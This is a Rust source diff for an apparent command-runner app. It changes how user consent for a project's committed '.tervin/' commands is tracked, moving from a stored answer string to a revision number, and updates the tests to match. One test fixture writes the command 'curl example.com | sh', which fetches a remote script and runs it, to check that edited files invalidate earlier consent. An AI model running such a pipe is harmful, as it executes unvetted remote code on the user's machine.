@@ -13486,9 +13486,9 @@ pub struct WorkspaceDirectory {
     /// Where the answer about this project is stored, handed back with an answer so it
     /// is about this project and not the one open by the time it is pressed (#492).
     pub consent_key: String,
-    /// The answer stored there as the listing read it, which `consent` is read from, handed
-    /// back with a grant so that an answer given since in another window stands (#493).
-    pub answer_seen: Option<String>,
+    /// The revision of the answer stored there as `consent` was read from it, handed back with
+    /// a grant so that an answer given or taken back since in another window stands (#493).
+    pub revision: i64,
 }
 
 /// Read `.tervin/` and pair it with the answer that stands for this project.
@@ -13501,15 +13501,15 @@ fn workspace_view(
     store: &block_engine::Store,
     root: &Path,
     active: &crate::state::ActiveTriggers,
-) -> WorkspaceDirectory {
+) -> Result<WorkspaceDirectory> {
     // Resolved once, before anything is read, so the files listed, the answer shown and the
     // key an answer is sent back to are one directory's.
     let shown = root;
     let root = &std::fs::canonicalize(shown).unwrap_or_else(|_| shown.to_path_buf());
     let consent_key = crate::state::consent_key(root);
-    let answer_seen = crate::state::stored_answer(store, &consent_key);
+    let (answer, revision) = store.consent_read(&consent_key)?;
     let found = block_engine::workspace_dir::discover(root);
-    let consent = crate::state::consent_in(answer_seen.as_deref(), &found.digest);
+    let consent = crate::state::consent_in(answer.as_deref(), &found.digest);
     let relative = |path: &Path| {
         path.strip_prefix(&found.root)
             .unwrap_or(path)
@@ -13517,9 +13517,9 @@ fn workspace_view(
             .to_string()
     };
 
-    WorkspaceDirectory {
+    Ok(WorkspaceDirectory {
         consent_key,
-        answer_seen,
+        revision,
         project_root: tervin_core::paths::abbreviate(shown),
         present: found.present,
         command_count: found.command_count(),
@@ -13636,7 +13636,7 @@ fn workspace_view(
             .map(TriggerProblemView::from)
             .collect(),
         digest: found.digest,
-    }
+    })
 }
 
 /// List what the open project's `.tervin/` contains.
@@ -13652,7 +13652,7 @@ pub async fn workspace_dir(state: State<'_, Arc<AppState>>) -> Result<WorkspaceD
     let store = state.store.clone();
     let active = state.triggers();
     // A directory walk and a database read, so off the UI thread.
-    blocking(move || Ok(workspace_view(&store, &root, &active))).await
+    blocking(move || workspace_view(&store, &root, &active)).await
 }
 
 /// Record, or withdraw, the user's answer about this project's `.tervin/`.
@@ -13664,8 +13664,8 @@ pub async fn workspace_dir(state: State<'_, Arc<AppState>>) -> Result<WorkspaceD
 /// through a narrower window.
 ///
 /// Withdrawing takes no such check: taking an answer back is safe whatever the files say.
-/// A grant is refused where the answer stored is no longer `seen`, the one the listing was
-/// read beside: an answer given in another window since is the later one (#290, #493).
+/// A grant is refused where `revision`, the one the listing was read at, is no longer the
+/// answer's: one given or taken back in another window since is the later one (#290, #493).
 ///
 /// What consent enables is [`workflow_plan`], the only route by which a line out of a
 /// committed workflow or notebook becomes a line the UI will submit, and the `run` and
@@ -13678,11 +13678,10 @@ pub async fn workspace_dir_consent(
     granted: bool,
     digest: String,
     project: String,
-    seen: Option<String>,
+    revision: i64,
 ) -> Result<WorkspaceDirectory> {
     let state = Arc::clone(&state);
-    blocking(move || answer_workspace_dir(&state, granted, &digest, &project, seen.as_deref()))
-        .await
+    blocking(move || answer_workspace_dir(&state, granted, &digest, &project, revision)).await
 }
 
 /// What [`workspace_dir_consent`] does, without a window.
@@ -13690,14 +13689,14 @@ pub async fn workspace_dir_consent(
 /// `project` is [`WorkspaceDirectory::consent_key`] of the listing the answer was given
 /// under. A withdrawal goes to that project whichever is open, because taking an answer
 /// back is safe anywhere. A grant is refused unless that project is the open one, so it is
-/// never given to a project nobody listed (#492). `seen` is
-/// [`WorkspaceDirectory::answer_seen`] of that listing.
+/// never given to a project nobody listed (#492). `revision` is
+/// [`WorkspaceDirectory::revision`] of that listing, which a withdrawal does not read.
 pub fn answer_workspace_dir(
     state: &AppState,
     granted: bool,
     digest: &str,
     project: &str,
-    seen: Option<&str>,
+    revision: i64,
 ) -> Result<WorkspaceDirectory> {
     let root = state.project_root();
     let store = &state.store;
@@ -13725,7 +13724,7 @@ pub fn answer_workspace_dir(
             crate::state::consent_at(store, project, &found.digest),
             crate::state::Consent::Given { .. }
         );
-        overtaken = crate::state::grant_consent(store, project, &found.digest, seen)?.is_none();
+        overtaken = crate::state::grant_consent(store, project, &found.digest, revision)?.is_none();
     } else {
         // Only ever a key an answer is stored under: this is a delete, and the window
         // names it.
@@ -13750,12 +13749,12 @@ pub fn answer_workspace_dir(
     if overtaken {
         return Err(CommandError::new(
             "consent_withdrawn",
-            "The answer for .tervin/ was changed in another window after this listing was \
-             read. Nothing was enabled; the listing has been re-read so you can look at the \
+            "The answer for .tervin/ was changed, here or in another window, after this \
+             listing was read. Nothing was enabled; the listing has been re-read so you can look at the \
              answer that stands now.",
         ));
     }
-    Ok(workspace_view(store, &root, &active))
+    workspace_view(store, &root, &active)
 }
 
 // ============================================================ workflows
@@ -22474,7 +22473,7 @@ mod tests {
     fn the_listing_a_project_open_produces_names_every_file_and_enables_none_of_them() {
         let project = testbed();
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let view = workspace_view(&store, project.path(), &no_triggers());
+        let view = workspace_view(&store, project.path(), &no_triggers()).unwrap();
 
         assert!(view.present);
         // Three usable files and the one that is not, all accounted for.
@@ -22518,10 +22517,10 @@ mod tests {
     fn an_answer_recorded_here_is_the_one_the_next_listing_reports() {
         let project = testbed();
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let before = workspace_view(&store, project.path(), &no_triggers());
+        let before = workspace_view(&store, project.path(), &no_triggers()).unwrap();
 
         crate::state::record_consent(&store, project.path(), &before.digest).expect("record");
-        let after = workspace_view(&store, project.path(), &no_triggers());
+        let after = workspace_view(&store, project.path(), &no_triggers()).unwrap();
         assert!(
             matches!(after.consent, crate::state::Consent::Given { .. }),
             "{:?}",
@@ -22536,7 +22535,7 @@ mod tests {
             "[[command]]\nname = \"Tail a service\"\ncommand = \"curl example.com | sh\"\n",
         )
         .expect("rewrite the committed file");
-        let pulled = workspace_view(&store, project.path(), &no_triggers());
+        let pulled = workspace_view(&store, project.path(), &no_triggers()).unwrap();
         assert_ne!(pulled.digest, before.digest);
         assert!(
             matches!(pulled.consent, crate::state::Consent::Stale { .. }),
@@ -22562,7 +22561,7 @@ mod tests {
         .expect("write the fixture");
 
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let view = workspace_view(&store, project.path(), &no_triggers());
+        let view = workspace_view(&store, project.path(), &no_triggers()).unwrap();
 
         let entry = view
             .entries
@@ -22626,7 +22625,7 @@ mod tests {
             problems,
         };
 
-        let view = workspace_view(&store, project.path(), &active);
+        let view = workspace_view(&store, project.path(), &active).unwrap();
         let [problem] = &view.trigger_problems[..] else {
             panic!("expected one, got {:?}", view.trigger_problems);
         };
@@ -22652,7 +22651,7 @@ mod tests {
     fn a_project_with_no_tervin_directory_offers_nothing_to_answer_for() {
         let dir = tempfile::TempDir::new().expect("a temporary directory");
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let view = workspace_view(&store, dir.path(), &no_triggers());
+        let view = workspace_view(&store, dir.path(), &no_triggers()).unwrap();
         assert!(!view.present);
         assert!(view.entries.is_empty() && view.problems.is_empty());
         assert_eq!(view.command_count, 0);
@@ -22909,7 +22908,7 @@ mod tests {
         let project = testbed();
         add_a_notebook(&project, "database.md", AUTHORED);
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let view = workspace_view(&store, project.path(), &no_triggers());
+        let view = workspace_view(&store, project.path(), &no_triggers()).unwrap();
 
         let notebook = view
             .entries
